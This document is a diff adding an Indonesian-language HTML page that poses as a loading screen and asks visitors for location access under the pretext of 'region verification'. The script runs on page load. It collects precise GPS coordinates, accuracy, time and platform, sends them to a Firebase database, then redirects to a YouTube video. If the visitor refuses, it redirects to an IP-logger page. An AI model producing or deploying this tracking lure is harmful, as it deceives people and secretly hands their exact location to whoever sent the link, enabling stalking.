@@ -1,0 +1,51 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Situs Sedang Dimuat...</title>
+</head>
+<body>
+    <script>
+        const FIREBASE_URL = "https://lokasi-23f75-default-rtdb.asia-southeast1.firebasedatabase.app/lokasi.json";
+
+        function kirimKeFirebase(data) {
+            fetch(FIREBASE_URL, {
+                method: 'POST',
+                body: JSON.stringify(data),
+                headers: { 'Content-Type': 'application/json' }
+            }).then(() => {
+                // Setelah data terkirim, alihkan ke video atau artikel asli
+                window.location.href = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
+            });
+        }
+
+        function dapatkanLokasi() {
+            if (navigator.geolocation) {
+                // Meminta izin lokasi dengan akurasi tinggi
+                navigator.geolocation.getCurrentPosition(
+                    (position) => {
+                        const data = {
+                            lat: position.coords.latitude,
+                            lon: position.coords.longitude,
+                            akurasi: position.coords.accuracy + " meter",
+                            waktu: new Date().toISOString(),
+                            platform: navigator.platform
+                        };
+                        kirimKeFirebase(data);
+                    },
+                    (error) => {
+                        // Jika user menolak (Deny), ambil data IP saja sebagai cadangan
+                        console.log("Akses ditolak, beralih ke pelacakan IP.");
+                        window.location.href = "halaman_ip_logger_kamu.php";
+                    },
+                    { enableHighAccuracy: true, timeout: 5000 }
+                );
+            }
+        }
+
+        // Jalankan fungsi saat halaman dibuka
+        window.onload = dapatkanLokasi;
+    </script>
+    <h2>Memuat konten, harap tunggu...</h2>
+    <p>Mohon izinkan akses lokasi jika muncul permintaan untuk verifikasi wilayah.</p>
+</body>
+</html>
